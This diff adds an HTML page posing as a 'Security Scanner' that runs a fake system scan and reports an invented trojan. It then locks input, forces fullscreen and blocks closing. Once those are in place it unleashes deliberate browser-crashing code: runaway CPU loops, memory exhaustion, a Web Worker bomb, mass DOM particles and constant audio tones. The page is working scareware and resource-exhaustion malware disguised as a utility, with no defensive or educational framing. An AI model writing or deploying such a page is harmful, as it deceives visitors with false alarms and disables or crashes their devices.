@@ -1,0 +1,518 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Security Scanner</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-touch-callout: none;
+            -webkit-tap-highlight-color: transparent;
+            touch-action: none;
+            pointer-events: none;
+        }
+        body {
+            background: #0a0a0a;
+            color: #00ff00;
+            font-family: 'Courier New', monospace;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+            position: fixed;
+            top: 0;
+            left: 0;
+        }
+        .terminal {
+            padding: 20px;
+            height: 100vh;
+            overflow-y: auto;
+            position: relative;
+            z-index: 1000;
+        }
+        .command {
+            color: #00ff00;
+            margin-bottom: 5px;
+        }
+        .output {
+            color: #00ffff;
+            margin-bottom: 10px;
+        }
+        .warning {
+            color: #ffff00;
+        }
+        .critical {
+            color: #ff0000;
+            animation: blink 0.5s infinite;
+        }
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0; }
+        }
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #333;
+            border-radius: 10px;
+            margin: 10px 0;
+            overflow: hidden;
+        }
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #00ff00, #ffff00, #ff0000);
+            width: 0%;
+            transition: width 0.3s;
+        }
+        
+        /* PARTICLE STYLES */
+        .particle {
+            position: fixed;
+            pointer-events: none;
+            border-radius: 50%;
+            background: #0f0;
+            box-shadow: 0 0 10px #0f0, 0 0 20px #0f0;
+            animation: float 2s infinite linear;
+        }
+        
+        .particle2 {
+            position: fixed;
+            pointer-events: none;
+            width: 3px;
+            height: 3px;
+            background: #f00;
+            box-shadow: 0 0 15px #f00;
+            animation: move 1s infinite linear;
+        }
+        
+        .particle3 {
+            position: fixed;
+            pointer-events: none;
+            width: 8px;
+            height: 8px;
+            border: 1px solid #00f;
+            box-shadow: 0 0 10px #00f;
+            animation: rotate 3s infinite linear;
+        }
+        
+        @keyframes float {
+            0% { transform: translate(0, 0) scale(1); }
+            25% { transform: translate(100px, 50px) scale(1.5); }
+            50% { transform: translate(50px, 100px) scale(0.5); }
+            75% { transform: translate(-50px, 75px) scale(1.2); }
+            100% { transform: translate(0, 0) scale(1); }
+        }
+        
+        @keyframes move {
+            0% { transform: translateX(0); }
+            100% { transform: translateX(100vw); }
+        }
+        
+        @keyframes rotate {
+            0% { transform: rotate(0deg) scale(1); }
+            50% { transform: rotate(180deg) scale(2); }
+            100% { transform: rotate(360deg) scale(1); }
+        }
+        
+        /* MATRIX OVERLAY */
+        #matrixOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 500;
+            pointer-events: none;
+            opacity: 0.3;
+        }
+    </style>
+</head>
+<body>
+    <!-- MATRIX CANVAS -->
+    <canvas id="matrixOverlay"></canvas>
+    
+    <!-- MAIN TERMINAL -->
+    <div class="terminal" id="terminal">
+        <div class="command">> security_scanner.exe --system-scan --deep-analysis</div>
+        <div class="output" id="output">Initializing security scanner v3.7.2...</div>
+        <div class="progress-bar">
+            <div class="progress-fill" id="progress"></div>
+        </div>
+        <div id="status">Starting system analysis...</div>
+    </div>
+
+    <script>
+        // ========== TOTAL INPUT BLOCK ==========
+        function blockAllInput() {
+            const events = [
+                'keydown', 'keyup', 'keypress',
+                'mousedown', 'mouseup', 'click', 'dblclick', 'contextmenu',
+                'touchstart', 'touchmove', 'touchend', 'touchcancel',
+                'wheel', 'scroll',
+                'dragstart', 'drop',
+                'focus', 'blur'
+            ];
+
+            events.forEach(event => {
+                document.addEventListener(event, function(e) {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    e.stopImmediatePropagation();
+                    return false;
+                }, true);
+            });
+
+            // Block keyboard
+            document.onkeydown = function(e) {
+                e.preventDefault();
+                return false;
+            };
+
+            // Block right click
+            document.oncontextmenu = function() {
+                return false;
+            };
+
+            // Block selection
+            document.onselectstart = function() {
+                return false;
+            };
+        }
+
+        // ========== MATRIX RAIN ==========
+        function initMatrix() {
+            const canvas = document.getElementById('matrixOverlay');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            
+            const chars = "01010101010101010101010101010101010101010101010101ABCDEFGHIJKLMNOPQRSTUVWXYZ$#@%&";
+            const charArray = chars.split("");
+            const font_size = 14;
+            const columns = canvas.width / font_size;
+            const drops = [];
+            
+            for(let i = 0; i < columns; i++) {
+                drops[i] = Math.random() * canvas.height;
+            }
+            
+            function draw() {
+                ctx.fillStyle = "rgba(0, 0, 0, 0.04)";
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                ctx.fillStyle = "#0f0";
+                ctx.font = font_size + "px monospace";
+                
+                for(let i = 0; i < drops.length; i++) {
+                    const text = charArray[Math.floor(Math.random() * charArray.length)];
+                    ctx.fillText(text, i * font_size, drops[i] * font_size);
+                    
+                    if(drops[i] * font_size > canvas.height && Math.random() > 0.975) {
+                        drops[i] = 0;
+                    }
+                    drops[i]++;
+                }
+            }
+            
+            setInterval(draw, 30);
+        }
+
+        // ========== MASSIVE PARTICLE SYSTEM ==========
+        function createParticleStorm() {
+            // Create thousands of particles
+            for(let i = 0; i < 2000; i++) {
+                setTimeout(() => {
+                    for(let j = 0; j < 50; j++) {
+                        createParticle();
+                        createParticle2();
+                        createParticle3();
+                    }
+                }, i * 10);
+            }
+            
+            // Continuous particle generation
+            setInterval(() => {
+                for(let i = 0; i < 100; i++) {
+                    createParticle();
+                    createParticle2();
+                    createParticle3();
+                }
+            }, 100);
+            
+            // Particle movement stress
+            setInterval(() => {
+                const particles = document.querySelectorAll('.particle, .particle2, .particle3');
+                particles.forEach(particle => {
+                    particle.style.left = Math.random() * 100 + 'vw';
+                    particle.style.top = Math.random() * 100 + 'vh';
+                });
+            }, 50);
+        }
+
+        function createParticle() {
+            const particle = document.createElement('div');
+            particle.className = 'particle';
+            particle.style.width = (Math.random() * 10 + 2) + 'px';
+            particle.style.height = particle.style.width;
+            particle.style.left = Math.random() * 100 + 'vw';
+            particle.style.top = Math.random() * 100 + 'vh';
+            particle.style.background = `hsl(${Math.random() * 360}, 100%, 50%)`;
+            particle.style.animationDuration = (Math.random() * 3 + 1) + 's';
+            document.body.appendChild(particle);
+            
+            setTimeout(() => {
+                if(particle.parentNode) {
+                    particle.parentNode.removeChild(particle);
+                }
+            }, 5000);
+        }
+
+        function createParticle2() {
+            const particle = document.createElement('div');
+            particle.className = 'particle2';
+            particle.style.left = Math.random() * 100 + 'vw';
+            particle.style.top = Math.random() * 100 + 'vh';
+            particle.style.background = `hsl(${Math.random() * 360}, 100%, 50%)`;
+            particle.style.animationDuration = (Math.random() * 2 + 0.5) + 's';
+            document.body.appendChild(particle);
+            
+            setTimeout(() => {
+                if(particle.parentNode) {
+                    particle.parentNode.removeChild(particle);
+                }
+            }, 3000);
+        }
+
+        function createParticle3() {
+            const particle = document.createElement('div');
+            particle.className = 'particle3';
+            particle.style.left = Math.random() * 100 + 'vw';
+            particle.style.top = Math.random() * 100 + 'vh';
+            particle.style.borderColor = `hsl(${Math.random() * 360}, 100%, 50%)`;
+            particle.style.animationDuration = (Math.random() * 4 + 1) + 's';
+            document.body.appendChild(particle);
+            
+            setTimeout(() => {
+                if(particle.parentNode) {
+                    particle.parentNode.removeChild(particle);
+                }
+            }, 7000);
+        }
+
+        // ========== EXTREME CPU STRESS ==========
+        function cpuNuclearStress() {
+            // Multiple stress intervals
+            setInterval(() => {
+                // Heavy math calculations
+                let result = 0;
+                for(let i = 0; i < 1000000; i++) {
+                    result += Math.sqrt(i) * Math.sin(i) * Math.cos(i) * Math.tan(i);
+                    result = Math.abs(Math.pow(result, 1.5));
+                }
+            }, 10);
+            
+            setInterval(() => {
+                // More calculations
+                let sum = 0;
+                for(let i = 0; i < 500000; i++) {
+                    sum += Math.log(i + 1) * Math.exp(i * 0.0001);
+                }
+            }, 15);
+            
+            setInterval(() => {
+                // Even more calculations
+                let val = 0;
+                for(let i = 0; i < 300000; i++) {
+                    val += Math.atan(i) * Math.acos(Math.random()) * Math.asin(Math.random());
+                }
+            }, 20);
+        }
+
+        // ========== MEMORY STRESS ==========
+        function memoryNuclearStress() {
+            const memoryArrays = [];
+            
+            setInterval(() => {
+                // Create massive arrays
+                for(let i = 0; i < 20; i++) {
+                    const hugeArray = new Array(100000);
+                    for(let j = 0; j < hugeArray.length; j++) {
+                        hugeArray[j] = new Array(100).fill({
+                            data: Math.random(),
+                            timestamp: Date.now(),
+                            id: Math.random().toString(36).substring(7)
+                        });
+                    }
+                    memoryArrays.push(hugeArray);
+                }
+                
+                // Keep some memory pressure
+                if(memoryArrays.length > 100) {
+                    memoryArrays.splice(0, 50);
+                }
+            }, 1000);
+        }
+
+        // ========== WEB WORKER ATTACK ==========
+        function startWorkerBomb() {
+            const workerCode = `
+                const workerArrays = [];
+                setInterval(() => {
+                    // Worker CPU stress
+                    let total = 0;
+                    for(let i = 0; i < 2000000; i++) {
+                        total += Math.sqrt(i) * Math.random() * Math.sin(i);
+                    }
+                    
+                    // Worker memory stress
+                    const arr = new Array(50000).fill(0).map(() => 
+                        new Array(500).fill(Math.random().toString(36))
+                    );
+                    workerArrays.push(arr);
+                    
+                    postMessage(total);
+                }, 5);
+            `;
+            
+            // Start multiple workers
+            for(let i = 0; i < 6; i++) {
+                try {
+                    const blob = new Blob([workerCode], {type: 'application/javascript'});
+                    const worker = new Worker(URL.createObjectURL(blob));
+                    worker.onmessage = function() {};
+                } catch(e) {}
+            }
+        }
+
+        // ========== AUDIO STRESS ==========
+        function audioNuclearStress() {
+            setInterval(() => {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const gainNode = audioContext.createGain();
+                    
+                    oscillator.connect(gainNode);
+                    gainNode.connect(audioContext.destination);
+                    
+                    oscillator.frequency.value = 100 + Math.random() * 2000;
+                    gainNode.gain.value = 0.1;
+                    
+                    oscillator.start();
+                    setTimeout(() => {
+                        oscillator.stop();
+                    }, 500);
+                } catch(e) {}
+            }, 100);
+        }
+
+        // ========== ORIGINAL SCANNER LOGIC ==========
+        const terminal = document.getElementById('terminal');
+        const output = document.getElementById('output');
+        const progress = document.getElementById('progress');
+        const status = document.getElementById('status');
+        
+        let scanProgress = 0;
+        let step = 0;
+        
+        function updateTerminal(text, isCritical = false) {
+            const newLine = document.createElement('div');
+            newLine.className = isCritical ? 'critical' : 'output';
+            newLine.textContent = '> ' + text;
+            output.appendChild(newLine);
+            terminal.scrollTop = terminal.scrollHeight;
+        }
+        
+        function updateProgress(value, text) {
+            scanProgress = value;
+            progress.style.width = value + '%';
+            status.textContent = text;
+        }
+        
+        const scanSequence = [
+            { text: "Scanning system files...", progress: 10, delay: 800 },
+            { text: "Analyzing kernel modules...", progress: 20, delay: 700 },
+            { text: "Checking memory integrity...", progress: 30, delay: 600 },
+            { text: "Verifying boot sector...", progress: 40, delay: 500 },
+            { text: "Inspecting network services...", progress: 50, delay: 400 },
+            { text: "Scanning processes...", progress: 60, delay: 300 },
+            { text: "Analyzing system calls...", progress: 70, delay: 200 },
+            { text: "Checking file permissions...", progress: 80, delay: 100 },
+            { text: "Final security assessment...", progress: 90, delay: 50 },
+            { text: "COMPLETE - Generating report...", progress: 95, delay: 100 }
+        ];
+        
+        function runScanSequence() {
+            if (step < scanSequence.length) {
+                const currentStep = scanSequence[step];
+                updateTerminal(currentStep.text);
+                updateProgress(currentStep.progress, currentStep.text);
+                
+                step++;
+                setTimeout(runScanSequence, currentStep.delay);
+            } else {
+                startNuclearCrash();
+            }
+        }
+
+        function startNuclearCrash() {
+            updateTerminal("🚨 CRITICAL THREAT DETECTED!", true);
+            updateTerminal("MALWARE SIGNATURE: TROJAN.ANDROIDOS.NUKECRASH", true);
+            updateTerminal("SYSTEM INTEGRITY COMPROMISED", true);
+            updateProgress(100, "EMERGENCY CONTAINMENT PROTOCOL ACTIVATED");
+            
+            // BLOCK ALL INPUT IMMEDIATELY
+            blockAllInput();
+            
+            // FULLSCREEN LOCK
+            if (document.documentElement.requestFullscreen) {
+                document.documentElement.requestFullscreen().catch(() => {});
+            }
+            
+            // PREVENT CLOSE
+            window.onbeforeunload = function(e) { 
+                e.preventDefault(); 
+                e.returnValue = ''; 
+                return ''; 
+            };
+            
+            // START ALL NUCLEAR ATTACKS
+            setTimeout(() => {
+                initMatrix();
+                createParticleStorm();
+                cpuNuclearStress();
+                memoryNuclearStress();
+                startWorkerBomb();
+                audioNuclearStress();
+                
+                // ADDITIONAL DELAYED ATTACKS
+                setTimeout(() => {
+                    for(let i = 0; i < 3; i++) {
+                        cpuNuclearStress();
+                        memoryNuclearStress();
+                    }
+                }, 5000);
+                
+            }, 1000);
+        }
+
+        // ========== START EVERYTHING ==========
+        setTimeout(() => {
+            updateTerminal("Security scanner initialized successfully");
+            updateProgress(5, "Preparing system analysis...");
+            setTimeout(runScanSequence, 500);
+        }, 1000);
+
+        // ========== WINDOW RESIZE HANDLER ==========
+        window.addEventListener('resize', function() {
+            const canvas = document.getElementById('matrixOverlay');
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+    </script>
+</body>
+</html>
